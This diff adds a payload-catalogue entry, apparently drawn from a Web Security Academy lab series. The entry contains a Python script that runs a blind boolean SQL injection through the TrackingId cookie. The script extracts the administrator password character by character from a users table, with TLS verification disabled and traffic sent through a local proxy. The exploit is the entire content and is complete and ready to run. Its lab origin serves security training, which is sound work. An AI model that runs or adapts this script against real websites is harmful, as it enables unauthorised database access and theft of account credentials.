@@ -1,0 +1,60 @@
+id: wsa/sql-injection/lab-11/sqli-lab-11.py
+title: sqli-lab-11.py
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-11/sqli-lab-11.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/sql-injection/lab-11/sqli-lab-11.py
+source_license: GPL-3.0-or-later
+upstream_hash: ac2e67bb02631115135af426fafc0d305b846bcf3ff9991bbacf5da8c258374a
+ingest_hash: 553439460d09665a57579b62657bfbefadbde7ca4e994c87d12f01140497fc02
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # sqli-lab-11.py
+
+  ```python
+  import sys
+  import requests
+  import urllib3
+  import urllib
+
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+  proxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}
+
+  def sqli_password(url):
+      password_extracted = ""
+      for i in range(1,21):
+          for j in range(32,126):
+              sqli_payload = "' and (select ascii(substring(password,%s,1)) from users where username='administrator')='%s'--" % (i,j)
+              sqli_payload_encoded = urllib.parse.quote(sqli_payload)
+              cookies = {'TrackingId': 'dCqiyv8E4BfhhpHL' + sqli_payload_encoded, 'session': 'bdb4dZfXEcfucciq98jCIYBJW4NL7y7M'}
+              r = requests.get(url, cookies=cookies, verify=False, proxies=proxies)
+              if "Welcome" not in r.text:
+                  sys.stdout.write('\r' + password_extracted + chr(j))
+                  sys.stdout.flush()
+              else:
+                  password_extracted += chr(j)
+                  sys.stdout.write('\r' + password_extracted)
+                  sys.stdout.flush()
+                  break
+
+  def main():
+      if len(sys.argv) != 2:
+          print("(+) Usage: %s <url>" % sys.argv[0])
+          print("(+) Example: %s www.example.com" % sys.argv[0])
+
+      url = sys.argv[1]
+      print("(+) Retrieving administrator password...")
+      sqli_password(url)
+
+  if __name__ == "__main__":
+      main()
+  ```
